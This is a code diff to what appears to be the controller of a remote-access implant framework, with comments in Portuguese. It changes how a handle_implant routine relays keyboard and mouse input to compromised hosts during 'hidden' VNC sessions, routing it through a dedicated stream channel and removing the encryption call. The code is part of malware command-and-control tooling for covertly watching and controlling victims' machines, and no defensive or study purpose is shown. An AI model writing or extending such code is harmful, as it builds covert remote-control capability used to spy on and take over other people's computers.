@@ -151,15 +151,23 @@ async def handle_implant(reader: asyncio.StreamReader,
                 else:
                     stream_cmd = b"STREAM|hidden" if vnc.vnc_hidden(host_id) else b"STREAM"
                     await send_frame_async(writer, stream_cmd)
-                    vnc.vnc_activate(host_id)
-                    print(f"[*] VNC: STREAM enviado ao host_id={host_id} (hidden={vnc.vnc_hidden(host_id)})")
+                    print(f"[*] VNC: STREAM gatilho enviado ao host_id={host_id} (hidden={vnc.vnc_hidden(host_id)})")
 
-            # modo VNC ativo: pipe de frames, sem loop de tarefas
+            # modo VNC ativo: o implante abriu o DEDICADO (REGSTREAM) —
+            # os frames/input fluem por lá; o principal apenas aguarda
+            # o dedicado existir (pump dedicado cuida de tudo)
             if vnc.vnc_active(host_id):
                 if (inp := vnc.vnc_pop_input(host_id)) is not None:
                     from .crypto import crypt_buf
-                    writer.write(struct.pack(">I", len(inp)) + crypt_buf(inp))
-                    await writer.drain()
+                    w = vnc.vnc_writer(host_id, vnc.vnc_hidden(host_id))
+                    if w is not None:
+                        w.write(struct.pack(">I", len(inp)) + inp)
+                        await w.drain()
+                    else:
+                        # dedicado ainda não bound: manda pelo principal
+                        # (compat até o dedicado conectar)
+                        writer.write(struct.pack(">I", len(inp)) + inp)
+                        await writer.drain()
                 # tarefas enfileiradas durante o VNC: escape X + texto
                 # (o implante processa via streamCommandHook e responde)
                 while True:
